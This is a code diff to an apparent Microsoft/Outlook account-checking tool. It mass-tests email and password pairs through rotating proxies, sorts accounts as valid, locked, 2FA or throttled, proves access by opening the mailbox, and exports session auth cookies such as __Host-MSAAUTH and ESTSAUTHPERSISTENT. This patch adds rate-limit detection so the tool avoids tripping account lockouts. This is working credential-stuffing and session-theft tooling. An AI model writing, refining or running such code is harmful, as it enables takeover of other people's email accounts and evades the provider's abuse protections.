@@ -35,6 +35,16 @@ read as a wrong password and confirmed invalid. "try again" is out of `_BADPW`;
 those pages have their own group, `_PASSKEY_ERR`, and `_settle` returns a
 `passkey` token the caller recovers from. Bounded to PASSKEY_RECOVER.
 
+THE THROTTLE PAGE IS NOT A WRONG PASSWORD
+-----------------------------------------
+"We can't sign you in - You've used an incorrect account or password too many
+times" is a RATE LIMIT. It contains the bare word "incorrect", which `_BADPW`
+matched, so a throttled account was read as a wrong password AND retried - two
+more attempts against a counter that was already full. It has its own group,
+`_THROTTLE`, checked before `_BADPW`; the `throttle` token is not retried and is
+not sent to the mailbox, because a throttled session cannot open one. The
+verdict says throttled, not wrong.
+
 THE ESCAPE IS NOT ALWAYS A BUTTON
 ---------------------------------
 "Sign in another way" is a LINK on the fingerprint screen. `_click_escape` tries
@@ -51,57 +61,51 @@ VERDICT CONTRACT
   invalid   password rejected on TWO independent attempts, or no such account
   locked    locked / suspended / blocked / unusual activity
   twofa     password accepted, a REAL second factor is demanded
+  throttle  too many attempts on this account - not a password verdict
   error     transport, timeout, browser or proxy - not an account fact
 
 THE MAILBOX PROOF IS A DOM PROOF, AND IT RETRIES
 ------------------------------------------------
 The mailbox has to show a marker AND hold it for MAIL_STABLE seconds AND stay
-off every login host. A bounce at any point fails.
-
-Two things used to end a good account early. `ERR_ABORTED` - a goto fired while
-the login page was still redirecting - is now retried MAIL_GOTO_TRIES times. And
-`outlook.live.com/mail/0/` can land on the www.microsoft.com marketing page when
-OWA's silent auth answers `interaction_required`; that is named as an
-interstitial, the mail URL is retried once, and then it fails fast instead of
-burning the whole 30 s budget on a page that will never show a mailbox.
+off every login host. `ERR_ABORTED` is retried MAIL_GOTO_TRIES times. A bounce
+to the www.microsoft.com marketing page (OWA silent auth answered
+interaction_required) is named as an interstitial, the mail URL is retried once,
+then it fails fast instead of burning the budget on a page that never changes.
 
 LOGIN HOSTS AND INTERSTITIALS
 -----------------------------
 login.live.com, login.microsoft.com and login.microsoftonline.com are one tuple,
-`_LOGIN_HOSTS`. The marketing page is `_INTERSTITIAL`. "Still on a login host"
-and "on the marketing page" each mean one thing everywhere.
+`_LOGIN_HOSTS`. The marketing page is `_INTERSTITIAL`.
 
 ONE-SHOT RETRY ON A REJECTION
 -----------------------------
 A single refusal is not a verdict. `login()` re-runs the whole flow once on a
-fresh load, and only a second refusal returns `invalid`.
+fresh load, and only a second refusal returns `invalid`. A `throttle` is never
+retried.
 
 "HELP US PROTECT YOUR ACCOUNT" IS NOT 2FA
 -----------------------------------------
 It is a recovery nudge shown after a correct password and the mailbox opens
-straight through it. It has its own bucket. The account.live.com "Is your
-security info still accurate?" screen is the same nudge.
+straight through it. The account.live.com "Is your security info still
+accurate?" screen is the same nudge.
 
 PROXY ROTATION AND TRANSPORT RETRY
 ----------------------------------
 A proxy is fixed at browser launch, so a browser is launched per ACCOUNT.
 `sticky` keeps one node per account; otherwise a node is taken from a rotating
-cursor. A transport `error` is retried on a DIFFERENT node, TRANSPORT_TRIES
-times, before it is recorded. Picking once per worker made `sticky=False` rotate
-nothing and let one dead node cost a whole chunk.
+cursor. A transport `error` is retried on a DIFFERENT node before it is
+recorded.
 
 KEY COOKIES
 -----------
 `__Host-MSAAUTH` is the current auth token and `amsc` the MSAL artifact.
-`msal.cache.encryption` is set by OWA itself and belongs to the proof, not to a
-warning. The key export is ordered session-first.
+`msal.cache.encryption` is set by OWA itself and belongs to the proof.
 
 PROXY HEALTH GATE
 -----------------
-Two stages: a parallel TCP screen over the pool, then a real HTTPS request
-through an evenly spaced SAMPLE of the survivors. TCP alone is a lie - a node
-that accepts a socket can still refuse CONNECT, which is what let a 140-line
-pool pass a green gate and then time out three accounts.
+A parallel TCP screen over the pool, then a real HTTPS request through an
+evenly spaced SAMPLE of the survivors. TCP alone is a lie - a node that accepts
+a socket can still refuse CONNECT.
 
 WEBSHARE
 --------
@@ -115,23 +119,17 @@ where it goes and which thread paints it.
 
 INSPECTOR (DEBUG MODE)
 ----------------------
-`run_batch(inspect=...)` attaches a recorder to EACH account in the run, and
-`inspect_one()` does the same for a single account. A recorder writes a bundle
-next to the trace: console + pageerror + requestfailed, a network log, DOM
-snapshots, a click map of every visible control with a CSS path and a box, an
-overlay screenshot per checkpoint, script/style/iframe inventory, resource
-timings and storage keys. `zip_bundle()` packs it and `click` replays a click by
-map index or selector.
+`run_batch(inspect=...)` attaches a recorder to EACH account, and
+`inspect_one()` does the same for a single account. A recorder writes a bundle:
+console + pageerror + requestfailed, a network log, DOM snapshots, a click map of
+every visible control with a CSS path and a box, an overlay screenshot per
+checkpoint, script/style/iframe inventory, resource timings and storage keys.
+`zip_bundle()` packs it and `click` replays a click by map index or selector.
 
-WHICH CAPTURES, AND WHICH SCREENSHOTS
--------------------------------------
-`capture` is a set drawn from console / network / elements / sources /
-resources; console, network and elements are the defaults and the other two cost
-real time. `shot_statuses` is a set of FINAL STATUSES - take screenshots only
-for accounts that end in one of them. An empty set means never touch the
-screenshot path at all. Shots are written as they happen so a live panel can
-show them, then pruned at the end when the outcome is known and the account is
-not in the set.
+`capture` chooses the streams; console, network and elements are the defaults.
+`shot_statuses` is a set of FINAL STATUSES - screenshots are kept only for
+accounts that end in one. Shots are written as they happen so a live panel can
+show them, then pruned once the outcome is known.
 """
 
 from __future__ import annotations
@@ -168,8 +166,6 @@ SEL_PASSWORD = ("#passwordEntry", "input[name='passwd']", "input[type='password'
 SEL_SUBMIT = ("button[type='submit'][data-testid='primaryButton']",
               "#idSIButton9", "button[type='submit']")
 
-# Every route out of a passkey screen. The fluent build renders some of these as
-# links, not buttons - see _click_escape.
 PASSKEY_ESCAPES = (r"use your password", r"use my password", r"use a password",
                    r"sign in with a password", r"password instead",
                    r"sign in another way", r"other ways to sign in",
@@ -205,21 +201,18 @@ KEY_COOKIE_ORDER = (
 )
 KEY_COOKIE_NAMES = frozenset(KEY_COOKIE_ORDER)
 
-# Cookies that only exist after a real authentication.
 AUTH_COOKIE_NAMES = frozenset({
     "__Host-MSAAUTH", "amsc", "ESTSAUTHPERSISTENT", "ESTSAUTH",
     "x-ms-RefreshTokenCredential", "msal.cache.encryption",
 })
 
-# Inspector capture types and the defaults. The cheap, high-value three are on;
-# sources and resources cost a page walk each.
 CAPTURES = ("console", "network", "elements", "sources", "resources")
 DEFAULT_CAPTURES = ("console", "network", "elements")
-# Statuses a screenshot may be kept for. "Unexpected" is the four that are not
-# a clean pass; an empty set never shoots at all.
 STATUSES = ("valid", "twofa", "invalid", "locked", "error")
 DEFAULT_SHOT_STATUSES = ("twofa", "invalid", "locked", "error")
-_STATUS_ALIAS = {"passkey": "twofa", "nudge": "twofa", "unknown": "error"}
+# `throttle` is an error-class outcome, so it rides the error bucket for shots.
+_STATUS_ALIAS = {"passkey": "twofa", "nudge": "twofa", "unknown": "error",
+                 "throttle": "error"}
 
 GATE_MIN_ALIVE = 1
 GATE_MIN_FRACTION = 0.15
@@ -248,6 +241,10 @@ _2FA = ("approve sign in", "approve the sign-in", "enter code", "enter the code"
         "authenticator", "verify your identity")
 _NUDGE = ("help us protect your account", "add a phone", "keep your account secure",
           "add recovery", "protect your account", "security info")
+# A RATE LIMIT, not a rejection. "an incorrect account or password too many
+# times" carries the bare word "incorrect", which is why this is checked first.
+_THROTTLE = ("too many times", "can't sign you in", "cannot sign you in",
+             "might not be active yet")
 # A password rejection. "try again" is NOT here - the passkey error page says it.
 _BADPW = ("that password is incorrect", "account or password is incorrect",
           "your account or password is incorrect", "incorrect", "doesn't match",
@@ -262,15 +259,13 @@ _SUCCESS_HOSTS = ("outlook.live.com", "outlook.office365.com",
                   "account.microsoft.com", "outlook.office.com")
 _LOGIN_HOSTS = ("login.live.com", "login.microsoft.com",
                 "login.microsoftonline.com")
-# The marketing page OWA bounces to when its silent auth answers
-# interaction_required. Not a mailbox, and not an unknown page either.
 _INTERSTITIAL = ("www.microsoft.com", "microsoft.com/en-us/microsoft-365")
 
 _LOCK_IO = threading.Lock()
 
 
 def _map_status(status):
-    """Collapse a detail status onto the five the UI offers."""
+    """Collapse a detail status onto the five the UI offers for shots."""
     s = str(status or "error").lower()
     return _STATUS_ALIAS.get(s, s)
 
@@ -813,8 +808,8 @@ def _wait_password(page, t, budget=25.0):
 def _settle(page, t, budget=30.0):
     """Poll after the submit until something terminal is on screen.
 
-    Returns a TOKEN: left | kmsi | no-account | locked | 2fa | nudge |
-    bad-password | passkey | post-srf | timeout.
+    Returns a TOKEN: left | kmsi | no-account | locked | 2fa | throttle |
+    nudge | passkey | bad-password | post-srf | timeout.
     """
     end = time.time() + budget
     srf_since = None
@@ -827,9 +822,11 @@ def _settle(page, t, budget=30.0):
         if "stay signed in" in body:
             t("DOM", "stay-signed-in prompt")
             return "kmsi"
+        # throttle BEFORE bad-password: its text carries the bare "incorrect".
         for token, group in (("no-account", _NOACCT), ("locked", _LOCK),
-                             ("2fa", _2FA), ("passkey", _PASSKEY_ERR),
-                             ("nudge", _NUDGE), ("bad-password", _BADPW)):
+                             ("2fa", _2FA), ("throttle", _THROTTLE),
+                             ("passkey", _PASSKEY_ERR), ("nudge", _NUDGE),
+                             ("bad-password", _BADPW)):
             hit = next((s for s in group if s in body), None)
             if hit:
                 t("DOM", "signal: %s (%r)" % (token, hit))
@@ -867,7 +864,11 @@ def _read_outcome(page, t):
     for sig in _2FA:
         if sig in body:
             return "twofa", "second factor demanded"
-    # Before _BADPW and _NUDGE: the passkey page carries "try again".
+    # Before _BADPW: "an incorrect account or password too many times" is a rate
+    # limit, not a rejection.
+    for sig in _THROTTLE:
+        if sig in body:
+            return "throttle", "throttled - too many attempts, not a password verdict"
     for sig in _PASSKEY_ERR:
         if sig in body:
             return "passkey", "passkey attempt failed, password route exists"
@@ -912,11 +913,7 @@ def _has_auth_cookie(ctx):
 
 
 def _goto_mailbox(page, t, budget_ms=30000):
-    """Navigate to the mailbox, retrying an aborted navigation. (ok, error).
-
-    ERR_ABORTED means the previous page was still redirecting. It is not the
-    account and not the proxy, and one shot of it used to end the proof.
-    """
+    """Navigate to the mailbox, retrying an aborted navigation. (ok, error)."""
     try:
         page.wait_for_load_state("domcontentloaded", timeout=5000)
     except Exception:
@@ -961,9 +958,8 @@ def _confirm_mailbox(page, t, budget=30.0):
             _probe(page, "mailbox-password", kind="signal", shot=True)
             return False, "bounced back to a password field"
         if _on_interstitial(url):
-            # OWA's silent auth answered interaction_required and dropped us on
-            # the marketing page. It never grows a mailbox - name it, try the
-            # mail URL once more, then fail instead of waiting the budget out.
+            # OWA silent auth answered interaction_required. It never grows a
+            # mailbox - name it, try once more, then fail fast.
             _probe(page, "mailbox-interstitial", kind="signal", shot=True)
             if retried < MAIL_INTERSTITIAL_RETRY:
                 retried += 1
@@ -1022,6 +1018,8 @@ def _login_once(page, email, password, mode, t):
         t("WARN", "no email field; url=%s" % page.url)
         if any(sig in body for sig in _NOACCT):
             return "invalid", "no such account"
+        if any(sig in body for sig in _THROTTLE):
+            return "throttle", "throttled before the address step"
         if any(sig in body for sig in _PASSKEY):
             t("WARN", "passkey screen before any input")
             if not _wait_password(page, t, 15):
@@ -1068,6 +1066,8 @@ def _login_once(page, email, password, mode, t):
         body = _body(page)
         if any(sig in body for sig in _NOACCT):
             return "invalid", "no such account"
+        if any(sig in body for sig in _THROTTLE):
+            return "throttle", "throttled - too many attempts, no password field"
         if any(sig in body for sig in _PASSKEY):
             return "twofa", "passkey screen would not release a password field"
         if any(h in (page.url or "").lower() for h in _SUCCESS_HOSTS):
@@ -1123,6 +1123,10 @@ def _login_once(page, email, password, mode, t):
     t("STEP", "read as %s (%s)" % (status, detail))
     _probe(page, "outcome-%s" % status, kind="outcome")
 
+    # A throttle cannot open a mailbox, so it is not proved on one.
+    if status == "throttle":
+        return "throttle", detail
+
     if status in ("valid", "twofa", "nudge", "passkey", "unknown"):
         ok, why = _confirm_mailbox(page, t)
         if ok:
@@ -1140,7 +1144,11 @@ def _login_once(page, email, password, mode, t):
 
 def login(page, email, password, mode="block", trace=None, email_label="",
           attempts=ATTEMPTS):
-    """Run the sign-in, retrying a rejection once. Returns (status, detail)."""
+    """Run the sign-in, retrying a rejection once. Returns (status, detail).
+
+    `throttle` is never retried: a retry is another attempt against a counter
+    that is already full.
+    """
     def t(level, msg):
         if callable(trace):
             try:
@@ -1154,9 +1162,12 @@ def login(page, email, password, mode="block", trace=None, email_label="",
         if n > 1:
             t("STEP", "--- attempt %d/%d on a fresh load ---" % (n, attempts))
         status, detail = _login_once(page, email, password, mode, t)
-        if status != "invalid":
+        if status not in ("invalid", "throttle"):
             if n > 1:
                 detail = "%s (attempt %d)" % (detail, n)
+            return status, detail
+        if status == "throttle":
+            t("WARN", "attempt %d throttled - not retrying: %s" % (n, detail))
             return status, detail
         t("WARN", "attempt %d refused: %s" % (n, detail))
     return "invalid", "%s (confirmed on %d attempts)" % (detail, attempts)
@@ -1344,7 +1355,8 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                             browser.close()
                     except Exception:
                         pass
-                if row["status"] != "error" or n >= tries:
+                # A throttle is a real answer, not a node problem.
+                if row["status"] not in ("error",) or n >= tries:
                     break
                 t("WARN", "transport failure - that node did not carry the page",
                   email)
@@ -1465,8 +1477,7 @@ shot_NN_*.png     viewport screenshot with the click map drawn on it
 sources.json      script / stylesheet / iframe inventory
 resources.json    resource timings, storage keys, cookie names
 
-Screenshots are kept only for the statuses selected in the UI. Everything else
-is still recorded so the trail exists without the disk cost.
+Screenshots are kept only for the statuses selected in the UI.
 
 Read a clickmap, pick an index, and replay it with the "Click after the run"
 box - that is the button pin-point, headless.
@@ -1592,12 +1603,7 @@ _JS_RESOURCES = r"""
 
 
 class _Recorder:
-    """One account's inspector capture. Every method is defensive.
-
-    `capture` decides which streams are hooked at all. `shot_statuses` decides
-    which shots SURVIVE: shots are written as they happen so a live panel can
-    show them, and pruned in write_all once the outcome is known.
-    """
+    """One account's inspector capture. Every method is defensive."""
 
     MAX_CONSOLE = 2000
     MAX_NET = 3000
